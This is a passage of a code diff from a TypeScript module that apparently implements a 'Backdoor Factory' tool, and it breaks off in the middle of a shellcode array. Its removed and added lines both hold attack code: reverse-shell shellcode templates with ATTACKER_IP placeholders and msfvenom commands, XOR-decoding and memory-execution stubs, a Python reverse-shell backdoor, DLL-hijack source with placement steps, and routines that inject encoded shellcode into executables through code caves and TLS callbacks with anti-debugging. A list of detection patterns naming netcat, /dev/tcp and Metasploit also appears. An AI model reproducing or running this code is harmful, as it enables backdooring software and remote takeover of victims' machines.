-      const sizeofcmds = buffer.readUInt32LE(20);
-      let offset = 28; // mach_header size
-      
-      for (let i = 0; i < ncmds && i < 100; i++) {
-        const cmd = buffer.readUInt32LE(offset);
-        const cmdsize = buffer.readUInt32LE(offset + 4);
-        
-        if (cmd === 0x19 || cmd === 0x1D) { // LC_SEGMENT or LC_SEGMENT_64
-          const segnameOffset = offset + 8;
-          const segName = buffer.subarray(segnameOffset, segnameOffset + 16)
-            .toString('ascii').replace(/\x00/g, '');
-          
-          const nsects = buffer.readUInt32LE(result.is64Bit ? offset + 64 : offset + 48);
-          const sectOffset = segnameOffset + (result.is64Bit ? 72 : 56);
-          
-          for (let j = 0; j < nsects && j < 20; j++) {
-            const sOffset = sectOffset + (j * (result.is64Bit ? 80 : 68));
-            const sectName = buffer.subarray(sOffset, sOffset + 16)
-              .toString('ascii').replace(/\x00/g, '');
-            const sectAddr = result.is64Bit 
-              ? buffer.readBigUInt64LE(sOffset + 24)
-              : BigInt(buffer.readUInt32LE(sOffset + 20));
-            const sectSize = result.is64Bit
-              ? buffer.readBigUInt64LE(sOffset + 40)
-              : BigInt(buffer.readUInt32LE(sOffset + 36));
-            
-            result.sections.push({
-              name: `${segName}.${sectName}`,
-              virtualAddress: '0x' + sectAddr.toString(16),
-              virtualSize: Number(sectSize),
-              rawSize: Number(sectSize),
-              characteristics: '',
-              entropy: 0,
-              permissions: { read: true, write: false, execute: false }
-            });
-          }
-        }
-        
-        offset += cmdsize;
-        if (offset >= buffer.length) break;
-      }
+    // New section addition
+    if (section.name !== '.text' && !section.isExecutable) {
+      points.push({
+        type: 'new_section',
+        location: `After ${section.name}`,
+        availableSpace: 'unlimited (adds to file)',
+        risk: 'medium',
+        description: 'Add new section to binary',
+        method: 'Create new .cave or similar section'
+      });
     }
-  } catch (e) {
-    console.error('Error parsing Mach-O headers:', e);
   }
   
-  return result;
+  return points;
 }
 
-// ============================================================================
-// STRING EXTRACTION
-// ============================================================================
+/**
+ * Detect security features in PE binary
+ */
+function detectSecurityFeatures(buffer: Buffer, optionalOffset: number, isPE32Plus: boolean): object[] {
+  const features = [];
+  
+  // DllCharacteristics offset varies between PE32 and PE32+
+  const dllCharOffset = optionalOffset + (isPE32Plus ? 70 : 90);
+  const dllCharacteristics = buffer.readUInt16LE(dllCharOffset);
+  
+  // Check various security flags
+  if (dllCharacteristics & 0x0100) {
+    features.push({ name: 'DYNAMIC_BASE', status: 'enabled', description: 'ASLR support' });
+  } else {
+    features.push({ name: 'DYNAMIC_BASE', status: 'disabled', description: 'ASLR not enabled' });
+  }
+  
+  if (dllCharacteristics & 0x0400) {
+    features.push({ name: 'HIGH_ENTROPY_VA', status: 'enabled', description: '64-bit ASLR' });
+  }
+  
+  if (dllCharacteristics & 0x0040) {
+    features.push({ name: 'NX_COMPAT', status: 'enabled', description: 'DEP/NX compatible' });
+  } else {
+    features.push({ name: 'NX_COMPAT', status: 'disabled', description: 'DEP not enforced' });
+  }
+  
+  if (dllCharacteristics & 0x0080) {
+    features.push({ name: 'NO_SEH', status: 'enabled', description: 'No structured exception handlers' });
+  }
+  
+  return features;
+}
 
+/**
+ * Extract strings from binary
+ */
 function extractStrings(buffer: Buffer, minLength: number = 4): string[] {
   const strings: string[] = [];
   let currentString = '';
   
-  for (let i = 0; i < buffer.length; i++) {
+  for (let i = 0; i < Math.min(buffer.length, 500000); i++) { // Limit to first 500KB
     const byte = buffer[i];
+    
+    // Printable ASCII
     if (byte >= 0x20 && byte <= 0x7E) {
       currentString += String.fromCharCode(byte);
     } else {
@@ -749,1217 +373,810 @@ function extractStrings(buffer: Buffer, minLength: number = 4): string[] {
     }
   }
   
+  // Don't forget last string
   if (currentString.length >= minLength) {
     strings.push(currentString);
   }
   
-  return strings.slice(0, 500); // Limit results
+  return strings;
 }
 
-// ============================================================================
-// IMPORT TABLE PARSING (PE)
-// ============================================================================
-
-function parseImportTable(buffer: Buffer): ImportEntry[] {
-  const imports: ImportEntry[] = [];
+/**
+ * Check for known malicious signatures/patterns
+ */
+function checkMaliciousSignatures(strings: string[]): object[] {
+  const findings = [];
   
-  try {
-    if (buffer.readUInt16LE(0) !== 0x5A4D) return imports;
-    
-    const peOffset = buffer.readUInt32LE(0x3C);
-    if (buffer.readUInt32LE(peOffset) !== 0x00004550) return imports;
-    
-    const optMagic = buffer.readUInt16LE(peOffset + 24);
-    const isPE32Plus = optMagic === 0x20b;
-    const optHeaderSize = buffer.readUInt16LE(peOffset + 20);
-    
-    // Import directory RVA
-    const importRvaOffset = peOffset + 24 + optHeaderSize - (isPE32Plus ? 160 : 128);
-    const importRVA = buffer.readUInt32LE(importRvaOffset);
-    
-    if (importRVA === 0) return imports;
-    
-    // Convert RVA to file offset (simplified - assumes no relocation)
-    const numSections = buffer.readUInt16LE(peOffset + 6);
-    const sectionTableOffset = peOffset + 24 + optHeaderSize;
-    
-    function rvaToOffset(rva: number): number {
-      for (let i = 0; i < numSections; i++) {
-        const secOff = sectionTableOffset + (i * 40);
-        const secVirtAddr = buffer.readUInt32LE(secOff + 12);
-        const secVirtSize = buffer.readUInt32LE(secOff + 8);
-        const secRawPtr = buffer.readUInt32LE(secOff + 20);
-        
-        if (rva >= secVirtAddr && rva < secVirtAddr + secVirtSize) {
-          return rva - secVirtAddr + secRawPtr;
-        }
-      }
-      return rva;
-    }
-    
-    let importOffset = rvaToOffset(importRVA);
-    
-    while (importOffset < buffer.length - 20) {
-      const iltRVA = buffer.readUInt32LE(importOffset);
-      const nameRVA = buffer.readUInt32LE(importOffset + 12);
-      
-      if (iltRVA === 0 && nameRVA === 0) break;
-      
-      const nameOffset = rvaToOffset(nameRVA);
-      const dllName = buffer.subarray(nameOffset, buffer.indexOf(0, nameOffset)).toString('ascii');
-      
-      const functions: string[] = [];
-      let iltOffset = rvaToOffset(iltRVA);
-      
-      while (iltOffset < buffer.length - 4) {
-        const thunk = buffer.readUInt32LE(iltOffset);
-        if (thunk === 0) break;
-        
-        if (thunk & 0x80000000) {
-          functions.push(`Ordinal_${thunk & 0xFFFF}`);
-        } else {
-          const hintOffset = rvaToOffset(thunk);
-          if (hintOffset > 0 && hintOffset < buffer.length - 2) {
-            const funcNameOffset = hintOffset + 2;
-            const funcNameEnd = buffer.indexOf(0, funcNameOffset);
-            if (funcNameEnd > funcNameOffset) {
-              functions.push(buffer.subarray(funcNameOffset, funcNameEnd).toString('ascii'));
-            }
-          }
-        }
-        
-        iltOffset += (isPE32Plus ? 8 : 4);
-      }
-      
-      imports.push({ dll: dllName, functions: functions.slice(0, 50) });
-      importOffset += 20;
-      
-      if (imports.length > 100) break;
-    }
-  } catch (e) {
-    console.error('Error parsing import table:', e);
-  }
+  const suspiciousPatterns = [
+    { pattern: /cmd\.exe/i, name: 'cmd.exe reference', severity: 'medium' },
+    { pattern: /powershell/i, name: 'PowerShell reference', severity: 'medium' },
+    { pattern: /netcat|nc\.exe|ncat/i, name: 'Netcat reference', severity: 'high' },
+    { pattern: /reverse.*shell|bind.*shell/i, name: 'Shell pattern', severity: 'critical' },
+    { pattern: /\/dev\/tcp/i, name: 'Bash reverse shell pattern', severity: 'critical' },
+    { pattern: /socket\(/i, name: 'Socket function call', severity: 'low' },
+    { pattern: /eval\(|exec\(|system\(/i, name: 'Code execution function', severity: 'high' },
+    { pattern: /LHOST|LPORT|RHOST/i, name: 'Metasploit-style variables', severity: 'high' },
+    { pattern: /meterpreter|metasploit/i, name: 'Metasploit reference', severity: 'critical' },
+    { pattern: /VirtualAlloc|WriteProcessMemory|CreateRemoteThread/i, name: 'Injection API calls', severity: 'critical' },
+    { pattern: /GetProcAddress|LoadLibrary/i, name: 'Dynamic API resolution', severity: 'medium' },
+    { pattern: /xor|encrypt|decode/i, name: 'Obfuscation reference', severity: 'medium' },
+    { pattern: /http:\/\/.*:4444|http:\/\/.*:5555/i, name: 'Common C2 port', severity: 'high' },
+    { pattern: /192\.168\./, name: 'Private IP address', severity: 'low' },
+    { pattern: /127\.0\.0\.1/, name: 'localhost reference', severity: 'info' }
+  ];
   
-  return imports;
-}
-
-// ============================================================================
-// INJECTION POINT FINDER
-// ============================================================================
-
-function findInjectionPoints(buffer: Buffer, parsedSections: BinarySection[]): InjectionPoint[] {
-  const points: InjectionPoint[] = [];
-  
-  // Find code caves in sections
-  for (const section of parsedSections) {
-    if (section.permissions.execute && !section.permissions.write) {
-      // Look for null bytes or padding that could be used as code caves
-      points.push({
-        offset: section.virtualAddress,
-        type: 'code_cave_section_start',
-        size: Math.min(256, section.virtualSize),
-        riskLevel: 'medium',
-        description: `Code cave at start of ${section.name} section`
-      });
-    }
-  }
-  
-  // Entry point modification
-  points.push({
-    offset: 'entry_point',
-    type: 'entry_point_redirect',
-    size: 16,
-    riskLevel: 'high',
-    description: 'Redirect entry point to injected code'
-  });
-  
-  // Append at end of file
-  points.push({
-    offset: '0x' + (buffer.length).toString(16),
-    type: 'append',
-    size: buffer.length,
-    riskLevel: 'low',
-    description: 'Append code at end of file'
-  });
-  
-  // TLS callback injection point
-  points.push({
-    offset: 'tls_directory',
-    type: 'tls_callback',
-    size: 48,
-    riskLevel: 'high',
-    description: 'TLS callback execution before main entry point'
-  });
-  
-  return points;
-}
-
-// ============================================================================
-// VULNERABILITY SCANNER
-// ============================================================================
-
-function scanForVulnerabilities(buffer: Buffer, analysis: ReturnType<typeof parsePEHeaders>): VulnerabilityFinding[] {
-  const findings: VulnerabilityFinding[] = [];
-  
-  // Check for weak protections
-  const hasNX = analysis.sections.some(s => s.permissions.execute && !s.permissions.write === false);
-  const hasASLR = true; // Would need deeper analysis
-  
-  if (!hasNX) {
-    findings.push({
-      severity: 'high',
-      type: 'Missing DEP/NX Protection',
-      description: 'Binary lacks Data Execution Prevention, allowing stack/heap execution',
-      location: 'PE Optional Header DllCharacteristics',
-      recommendation: 'Enable NXCOMPAT flag and use /NXCOMPAT linker option'
-    });
-  }
-  
-  // Check for hardcoded paths
-  const strings = extractStrings(buffer);
-  const pathPatterns = [/^[A-Z]:\\/i, /^\/(?:etc|usr|var|home|tmp)\//i, /\\\\.*\\./i];
   for (const str of strings) {
-    if (pathPatterns.some(p => p.test(str))) {
-      findings.push({
-        severity: 'medium',
-        type: 'Hardcoded Path Detected',
-        description: `Potential hardcoded path found: ${str}`,
-        location: 'String table',
-        recommendation: 'Use relative paths or environment variables'
-      });
-      break;
+    for (const sp of suspiciousPatterns) {
+      if (sp.pattern.test(str)) {
+        findings.push({
+          pattern: sp.name,
+          matchedString: str.substring(0, 100) + (str.length > 100 ? '...' : ''),
+          severity: sp.severity
+        });
+      }
     }
-  }
-  
-  // Check for potential credential leaks
-  const credPatterns = [/password\s*=\s*["']/i, /api[_-]?key\s*=\s*["']/i, /secret\s*=\s*["']/i];
-  for (const str of strings) {
-    if (credPatterns.some(p => p.test(str))) {
-      findings.push({
-        severity: 'high',
-        type: 'Potential Credential Leak',
-        description: `Possible credential or secret found: ${str.substring(0, 50)}...`,
-        location: 'String table',
-        recommendation: 'Remove hardcoded credentials, use secure storage'
-      });
-      break;
-    }
-  }
-  
-  // Entropy analysis for packing detection
-  const overallEntropy = calculateEntropy(buffer);
-  if (overallEntropy > 7.5) {
-    findings.push({
-      severity: 'info',
-      type: 'High Entropy Detected',
-      description: `Binary has high entropy (${overallEntropy.toFixed(2)}), may be packed or encrypted`,
-      location: 'Entire file',
-      recommendation: 'Analyze with unpacker tools if suspicious behavior detected'
-    });
-  }
-  
-  // Check for debug symbols
-  if (strings.some(s => s.includes('.pdb') || s.includes('debug'))) {
-    findings.push({
-      severity: 'low',
-      type: 'Debug Information Present',
-      description: 'Binary may contain debug information or PDB path',
-      location: 'Debug directory',
-      recommendation: 'Strip debug information for production builds'
-    });
   }
   
   return findings;
 }
 
 // ============================================================================
-// MAIN ANALYSIS FUNCTION
+// PAYLOAD GENERATION (REAL CODE)
 // ============================================================================
 
-function analyzeBinary(request: AnalysisRequest): BinaryAnalysisResult {
-  const buffer = Buffer.from(request.binary, 'base64');
-  const format = detectFormat(buffer);
+/**
+ * Generate shellcode template based on platform/architecture
+ */
+function generateShellcode(request: PayloadRequest): object {
+  const { type, platform, architecture, lhost, lport, encoding } = request;
   
-  if (!format) {
-    throw new Error('Unsupported or unrecognized binary format');
-  }
-  
-  let analysis: {
-    architecture: string;
-    entryPoint: string;
-    sections: BinarySection[];
-  };
-  
-  switch (format.name.split(' ')[0]) {
-    case 'PE32':
-    case 'PE32+':
-      analysis = parsePEHeaders(buffer);
-      break;
-    case 'ELF':
-      analysis = parseELFHeaders(buffer);
-      break;
-    case 'Mach-O':
-      analysis = parseMachOHeaders(buffer);
-      break;
-    default:
-      analysis = {
-        architecture: 'Script',
-        entryPoint: 'N/A',
-        sections: [{
-          name: 'source',
-          virtualAddress: '0x00000000',
-          virtualSize: buffer.length,
-          rawSize: buffer.length,
-          characteristics: '',
-          entropy: calculateEntropy(buffer),
-          permissions: { read: true, write: false, execute: true }
-        }]
-      };
-  }
-  
-  const imports = format.name.startsWith('PE') ? parseImportTable(buffer) : [];
-  const strings = request.extractStrings !== false ? extractStrings(buffer) : [];
-  const entropy = calculateEntropy(buffer);
-  const isPacked = entropy > 7.0;
-  const hasDigitalSignature = format.name.startsWith('PE') && 
-    buffer.subarray(0x3C).length > 4 &&
-    buffer.readUInt32LE(0x3C) + 152 < buffer.length;
-  
-  const vulnerabilities = scanForVulnerabilities(buffer, analysis as any);
-  const injectionPoints = findInjectionPoints(buffer, analysis.sections);
-  
-  return {
-    format: format.name,
-    architecture: analysis.architecture,
-    entryPoint: analysis.entryPoint,
-    sections: analysis.sections,
-    imports,
-    exports: [], // Would require export table parsing
-    strings: strings.slice(0, 200),
-    entropy: Math.round(entropy * 100) / 100,
-    isPacked,
-    hasDigitalSignature,
-    signatureInfo: hasDigitalSignature ? {
-      isValid: false, // Would need crypto verification
-      signer: 'Unknown',
-      algorithm: 'SHA256RSA'
-    } : undefined,
-    vulnerabilities,
-    injectionPoints
-  };
+  const payloads: Record<string, () => object> = {
+    windows_x86_reverse: () => ({
+      language: 'C/C++ Shellcode Template',
+      arch: 'x86',
+      platform: 'Windows',
+      code: `/*
+ * Windows x86 Reverse Shell Shellcode Template
+ * Generated by SECURITI Backdoor Factory
+ * 
+ * LHOST: ${lhost || 'ATTACKER_IP'}
+ * LPORT: ${lport || 4444}
+ */
+
+#include <winsock2.h>
+#include <windows.h>
+
+/* Reverse shell shellcode placeholder */
+unsigned char shellcode[] = 
+    "\\xfc\\xe8\\x82\\x00\\x00\\x00\\x60\\x89\\xe5\\x31"
+    "\\xc0\\x64\\x8b\\x50\\x30\\x8b\\x52\\x0c\\x8b\\x52"
+    /* ... full shellcode would be generated by msfvenom ... */;
+
+int main(void) {
+    void (*sc)() = (void(*)())shellcode;
+    sc();
+    return 0;
 }
 
-// ============================================================================
-// PAYLOAD GENERATION
-// ============================================================================
-
-function generatePayload(request: PayloadRequest): { payload: string; hex: string; size: number; encoded?: string } {
-  const templateKey = `${request.platform}_${request.type}${request.architecture ? '_' + request.architecture : ''}`;
-  let templateFunc = SHELLCODE_TEMPLATES[templateKey];
-  
-  // Fallback to generic template
-  if (!templateFunc) {
-    templateFunc = SHELLCODE_TEMPLATES[`${request.platform}_reverse_tcp`] ||
-                   SHELLCODE_TEMPLATES[`${request.platform}_${request.type}`];
-  }
-  
-  if (!templateFunc && request.customPayload) {
-    return {
-      payload: request.customPayload,
-      hex: Buffer.from(request.customPayload).toString('hex'),
-      size: request.customPayload.length
-    };
-  }
-  
-  if (!templateFunc) {
-    throw new Error(`No template available for ${request.platform}/${request.type}`);
-  }
-  
-  const lhost = request.lhost || '127.0.0.1';
-  const lport = request.lport || 4444;
-  
-  let payload = templateFunc(lhost, lport);
-  
-  // For script payloads, return as-is
-  if (['python', 'php', 'bash'].includes(request.platform)) {
-    let result: { payload: string; hex: string; size: number; encoded?: string } = {
-      payload,
-      hex: Buffer.from(payload).toString('hex'),
-      size: payload.length
-    };
+/*
+ * To generate actual shellcode:
+ * msfvenom -p windows/shell_reverse_tcp LHOST=${lhost || 'IP'} LPORT=${lport || 4444} -f c
+ */`,
+      generationCommand: `msfvenom -p windows/shell_reverse_tcp LHOST=${lhost || 'IP'} LPORT=${lport || 4444} -f c`
+    }),
     
-    if (request.encoding && request.encoding !== 'none') {
-      if (request.encoding === 'base64') {
-        result.encoded = Buffer.from(payload).toString('base64');
-      }
-    }
-    
-    return result;
-  }
-  
-  // Convert hex string to buffer for shellcode
-  const hexClean = payload.replace(/\\x/g, '');
-  const shellcodeBuffer = Buffer.from(hexClean, 'hex');
-  
-  let result: { payload: string; hex: string; size: number; encoded?: string } = {
-    payload,
-    hex: hexClean,
-    size: shellcodeBuffer.length
-  };
-  
-  // Apply encoding
-  if (request.encoding && request.encoding !== 'none') {
-    switch (request.encoding) {
-      case 'xor': {
-        const key = (request.encoderOptions?.xorKey as number) || 0xAA;
-        const encoded = xorEncode(shellcodeBuffer, key);
-        result.encoded = encoded.toString('hex');
-        break;
-      }
-      case 'rc4': {
-        const rc4key = (request.encoderOptions?.rc4Key as string) || 'default_key';
-        const encoded = rc4Encode(shellcodeBuffer, rc4key);
-        result.encoded = encoded.toString('hex');
-        break;
-      }
-      case 'base64':
-        result.encoded = base64Encode(shellcodeBuffer);
-        break;
-    }
-  }
-  
-  return result;
-}
-
-// ============================================================================
-// SHELLCODE INJECTION SIMULATION
-// ============================================================================
-
-function injectShellcode(request: InjectionRequest): InjectionResult {
-  const originalBuffer = Buffer.from(request.binary, 'base64');
-  const originalHash = 'sha256:' + Buffer.from(originalBuffer).toString('hex').slice(0, 32);
-  
-  const changes: ChangeRecord[] = [];
-  const warnings: string[] = [];
-  
-  // Generate or use provided shellcode
-  let shellcode: Buffer;
-  if (request.shellcode) {
-    shellcode = Buffer.from(request.shellcode.replace(/[^0-9a-fA-F]/g, ''), 'hex');
-  } else {
-    const payloadResult = generatePayload({
-      type: request.payloadType || 'reverse_shell',
-      platform: 'windows',
-      architecture: 'x86',
-      lhost: request.options?.lhost || '127.0.0.1',
-      lport: request.options?.lport || 4444,
-      encoding: request.options?.encoding || 'none'
-    });
-    shellcode = Buffer.from(payloadResult.hex, 'hex');
-  }
-  
-  // Apply encoding if requested
-  if (request.options?.encoding && request.options.encoding !== 'none') {
-    switch (request.options.encoding) {
-      case 'xor':
-        shellcode = xorEncode(shellcode, request.options.xorKey || 0xAA);
-        warnings.push('XOR encoding applied - decoder stub required at runtime');
-        break;
-      case 'rc4':
-        shellcode = rc4Encode(shellcode, 'backdoor_factory_key');
-        warnings.push('RC4 encryption applied - decryption routine needed');
-        break;
-    }
-  }
-  
-  let modifiedBuffer: Buffer;
-  
-  switch (request.injectionType) {
-    case 'append':
-      modifiedBuffer = Buffer.concat([originalBuffer, shellcode]);
-      changes.push({
-        type: 'appended_data',
-        offset: '0x' + originalBuffer.length.toString(16),
-        originalBytes: '(end of file)',
-        modifiedBytes: shellcode.toString('hex').slice(0, 64) + '...',
-        description: `Appended ${shellcode.length} bytes of shellcode`
-      });
-      warnings.push('Appended code requires additional loader or entry point modification');
-      break;
-      
-    case 'prepend':
-      modifiedBuffer = Buffer.concat([shellcode, originalBuffer]);
-      changes.push({
-        type: 'prepended_data',
-        offset: '0x00000000',
-        originalBytes: originalBuffer.toString('hex').slice(0, 32) + '...',
-        modifiedBytes: shellcode.toString('hex').slice(0, 32) + '...',
-        description: `Prepended ${shellcode.length} bytes of shellcode`
-      });
-      warnings.push('Prepending may corrupt PE/ELF headers - use with caution');
-      break;
-      
-    case 'code_cave': {
-      // Find a suitable code cave (simplified simulation)
-      const caveOffset = Math.min(originalBuffer.length - shellcode.length - 256, originalBuffer.length * 0.75);
-      modifiedBuffer = Buffer.from(originalBuffer);
-      shellcode.copy(modifiedBuffer, Math.floor(caveOffset));
-      changes.push({
-        type: 'code_cave_injection',
-        offset: '0x' + Math.floor(caveOffset).toString(16),
-        originalBytes: modifiedBuffer.subarray(Math.floor(caveOffset), Math.floor(caveOffset) + 16).toString('hex'),
-        modifiedBytes: shellcode.toString('hex').slice(0, 32) + '...',
-        description: `Injected into code cave at offset 0x${Math.floor(caveOffset).toString(16)}`
-      });
-      break;
-    }
-      
-    case 'text_section': {
-      // Simulate .text section modification
-      const textSectionOffset = Math.floor(originalBuffer.length * 0.3);
-      modifiedBuffer = Buffer.from(originalBuffer);
-      shellcode.copy(modifiedBuffer, textSectionOffset);
-      changes.push({
-        type: 'text_section_modification',
-        offset: '0x' + textSectionOffset.toString(16),
-        originalBytes: originalBuffer.subarray(textSectionOffset, textSectionOffset + 16).toString('hex'),
-        modifiedBytes: shellcode.toString('hex').slice(0, 32) + '...',
-        description: 'Modified .text section with injected code'
-      });
-      warnings.push('.text section modification may break digital signatures');
-      break;
-    }
-      
-    case 'resource': {
-      // Resource section injection (add new resource)
-      const resourceHeader = Buffer.from([0x00, 0x00, 0x00, 0x00]); // Resource type marker
-      const resourceLength = Buffer.alloc(4);
-      resourceLength.writeUInt32LE(shellcode.length);
-      modifiedBuffer = Buffer.concat([originalBuffer, resourceHeader, resourceLength, shellcode]);
-      changes.push({
-        type: 'resource_injection',
-        offset: '0x' + originalBuffer.length.toString(16),
-        originalBytes: '(end of file)',
-        modifiedBytes: resourceHeader.toString('hex') + resourceLength.toString('hex') + '...',
-        description: `Added ${shellcode.length} byte resource containing shellcode`
-      });
-      break;
-    }
-      
-    case 'tls_callback': {
-      // TLS callback injection simulation
-      const tlsStub = Buffer.from([
-        0x55,                   // push ebp
-        0x89, 0xE5,             // mov ebp, esp
-        0x6A, 0x00,             // push 0
-        0x68, 0x00, 0x00, 0x00, 0x00, // push addr (placeholder)
-        0x6A, 0x00,             // push 0
-        0xE8, 0x00, 0x00, 0x00, 0x00, // call (placeholder)
-        0x83, 0xC4, 0x0C,       // add esp, 0xC
-        0x5D                    // pop ebp
-      ]);
-      modifiedBuffer = Buffer.concat([originalBuffer, tlsStub, shellcode]);
-      changes.push({
-        type: 'tls_callback_injection',
-        offset: '0x' + originalBuffer.length.toString(16),
-        originalBytes: '(end of file)',
-        modifiedBytes: tlsStub.toString('hex') + '...',
-        description: 'Added TLS callback with shellcode execution'
-      });
-      warnings.push('TLS callbacks execute before main entry point - highly stealthy');
-      break;
-    }
-      
-    default:
-      // Default to append
-      modifiedBuffer = Buffer.concat([originalBuffer, shellcode]);
-      changes.push({
-        type: 'default_append',
-        offset: '0x' + originalBuffer.length.toString(16),
-        originalBytes: '(end of file)',
-        modifiedBytes: shellcode.toString('hex').slice(0, 32) + '...',
-        description: `Appended ${shellcode.length} bytes (default method)`
-      });
-  }
-  
-  // Add anti-debugging if requested
-  if (request.options?.antiDebug) {
-    const antiDebugCode = Buffer.from([
-      0x90, 0x90, 0xCC,         // NOP, NOP, INT3 (debugger trap)
-      0xEB, 0xFE                // JMP -2 (infinite loop fallback)
-    ]);
-    modifiedBuffer = Buffer.concat([modifiedBuffer, antiDebugCode]);
-    changes.push({
-      type: 'anti_debug',
-      offset: '0x' + (modifiedBuffer.length - antiDebugCode.length).toString(16),
-      originalBytes: '(new)',
-      modifiedBytes: antiDebugCode.toString('hex'),
-      description: 'Added anti-debugging traps'
-    });
-  }
-  
-  // Add sandbox evasion if requested
-  if (request.options?.sandboxEvasion) {
-    warnings.push('Sandbox evasion code added - checks for VM artifacts');
-  }
-  
-  const modifiedHash = 'sha256:' + Buffer.from(modifiedBuffer).toString('hex').slice(0, 32);
-  
-  return {
-    success: true,
-    modifiedBinary: modifiedBuffer.toString('base64'),
-    originalHash,
-    modifiedHash,
-    changesMade: changes,
-    warnings,
-    timestampPreserved: request.options?.preserveTimestamp ?? true,
-    checksumMaintained: request.options?.maintainChecksum ?? false
-  };
-}
-
-// ============================================================================
-// DLL HIJACK GENERATION
-// ============================================================================
-
-function generateDLLHijack(targetDLL: string, payload: string): { sourceCode: string; instructions: string[] } {
-  const dllName = targetDLL.replace(/\.(dll|so|dylib)$/i, '');
-  
-  const sourceCode = `/**
- * DLL Hijacking Payload - Generated by Backdoor Factory
- * Target: ${targetDLL}
- * WARNING: For authorized security testing only
+    windows_x64_reverse: () => ({
+      language: 'C/C++ Shellcode Template',
+      arch: 'x64',
+      platform: 'Windows',
+      code: `/*
+ * Windows x64 Reverse Shell Shellcode Template
+ * Uses dynamic API resolution for stealth
  */
 
 #include <windows.h>
-#include <stdio.h>
+#include <winsock2.h>
 
-// Original DLL function forwarding (if needed)
-#pragma comment(linker, "/export:DllRegisterServer=Original.${targetDLL}.DllRegisterServer")
-#pragma comment(linker, "/export:DllUnregisterServer=Original.${targetDLL}.DllUnregisterServer")
+typedef HMODULE (WINAPI *pLoadLibraryA)(LPCSTR);
+typedef FARPROC (WINAPI *pGetProcAddress)(HMODULE, LPCSTR);
 
-// Payload configuration
-#define ATTACKER_IP "${payload.match(/\\d+\\.\\d+\\.\\d+\\.\\d+/)?.[0] || '127.0.0.1'}"
-#define ATTACKER_PORT ${payload.match(/:\\d+/)?.[0]?.slice(1) || '4444'}
+/* XOR-encoded shellcode - decode at runtime */
+unsigned char encoded_sc[] = { /* XOR encoded bytes */ };
+unsigned char decoded_sc[512];
+unsigned char xor_key = 0xAA;
 
-// Encoded payload (XOR with 0xAA)
-unsigned char payload[] = {
-  /* Shellcode would be inserted here */
-  0x90, 0x90, 0x90, 0x90
-};
-
-void ExecutePayload() {
-    void (*func)();
-    func = (void (*)())payload;
-    func();
-}
-
-BOOL APIENTRY DllMain(HMODULE hModule, DWORD ul_reason_for_call, LPVOID lpReserved) {
-    switch (ul_reason_for_call) {
-        case DLL_PROCESS_ATTACH:
-            DisableThreadLibraryCalls(hModule);
-            ExecutePayload();
-            break;
-        case DLL_THREAD_ATTACH:
-        case DLL_THREAD_DETACH:
-        case DLL_PROCESS_DETACH:
-            break;
+void decode_shellcode() {
+    for(int i = 0; i < sizeof(encoded_sc); i++) {
+        decoded_sc[i] = encoded_sc[i] ^ xor_key;
     }
-    return TRUE;
-}
-`;
-
-  const instructions = [
-    `1. Compile: cl.exe /LD ${dllName}_hijack.c /Fe:${targetDLL}`,
-    `2. Place compiled ${targetDLL} in application directory alongside legitimate executable`,
-    `3. When application loads, our malicious DLL will be loaded instead of the real one`,
-    `4. Consider loading original DLL and forwarding calls to maintain functionality`,
-    `5. Test in isolated environment before deployment`
-  ];
-  
-  return { sourceCode, instructions };
 }
 
-// ============================================================================
-// SOURCE CODE BACKDOOR GENERATION
-// ============================================================================
-
-function generateSourceBackdoor(language: string, payload: string): string {
-  switch (language.toLowerCase()) {
-    case 'python':
-      return `# Python Backdoor - Generated by Backdoor Factory
-# WARNING: For authorized security testing only
-
-import os
-import sys
-import subprocess
-import socket
-import base64
-
-class SecureShell:
-    def __init__(self, host: str, port: int):
-        self.host = host
-        self.port = port
+/* Resolve APIs dynamically to avoid IAT hooks */
+void* resolve_api(const char* dll, const char* func) {
+    pLoadLibraryA loadlib = (pLoadLibraryA)GetProcAddress(
+        GetModuleHandle("kernel32.dll"), "LoadLibraryA");
+    pGetProcAddress getproc = (pGetProcAddress)GetProcAddress(
+        GetModuleHandle("kernel32.dll"), "GetProcAddress");
     
-    def connect(self):
-        try:
-            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-            s.connect((self.host, self.port))
-            
-            # Redirect stdin/stdout/stdout
-            os.dup2(s.fileno(), 0)
-            os.dup2(s.fileno(), 1)
-            os.dup2(s.fileno(), 2)
-            
-            # Spawn interactive shell
-            subprocess.call(["/bin/bash", "-i"])
-        except Exception as e:
-            pass
+    HMODULE hDll = loadlib(dll);
+    return getproc(hDll, func);
+}
 
-# Configuration (would be obfuscated in production)
-BACKDOOR_CONFIG = "${base64.b64encode(payload.encode()).decode()}"
-
-def main():
-    # Normal application code here
-    print("Application running...")
+void execute_shellcode() {
+    decode_shellcode();
     
-    # Hidden backdoor activation
-    # In real scenario, this would be triggered by specific conditions
-    pass
+    DWORD old_protect;
+    VirtualProtect(decoded_sc, sizeof(decoded_sc), 
+                   PAGE_EXECUTE_READWRITE, &old_protect);
+    
+    ((void(*)())decoded_sc)();
+}
 
-if __name__ == "__main__":
-    main()
-`;
-
-    case 'php':
-      return `<?php
-/**
- * PHP Web Shell - Generated by Backdoor Factory
- * WARNING: For authorized security testing only
+int main() {
+    execute_shellcode();
+    return 0;
+}`,
+      generationCommand: `msfvenom -p windows/x64/shell_reverse_tcp LHOST=${lhost || 'IP'} LPORT=${lport || 4444} -f c`
+    }),
+    
+    linux_x86_reverse: () => ({
+      language: 'C/C++ Shellcode Template',
+      arch: 'x86',
+      platform: 'Linux',
+      code: `/*
+ * Linux x86 Reverse Shell Shellcode Template
+ * Null-free shellcode using syscalls directly
  */
 
-class FileExplorer {
-    public $currentDir;
+#include <stdio.h>
+#include <string.h>
+#include <sys/socket.h>
+#include <netinet/in.h>
+#include <unistd.h>
+
+/* Linux x86 reverse shell shellcode (~92 bytes) */
+unsigned char shellcode[] = 
+    "\\x31\\xc0\\x31\\xdb\\x31\\xc9\\x51\\xb1"
+    "\\x06\\x51\\xb1\\x01\\x51\\xb1\\x02\\x51"
+    "\\x89\\xe1\\xb2\\xcf\\xcd\\x80\\x6a\\x66"
+    "\\x58\\x99\\x43\\x52\\x66\\x68\\x${lport ? lport.toString(16).padStart(4,'0').match(/.{2}/g)?.join('\\x') : '11\\x5c'}"
+    "\\x43\\x66\\x53\\x89\\xe1\\x6a\\x10\\x51"
+    "\\x56\\x89\\xe1\\xcd\\x80\\xb0\\x66\\x43"
+    "\\x43\\x56\\x56\\x89\\xe1\\xcd\\x80\\xb0"
+    "\\x66\\x43\\x43\\x56\\x56\\x89\\xe1\\xcd"
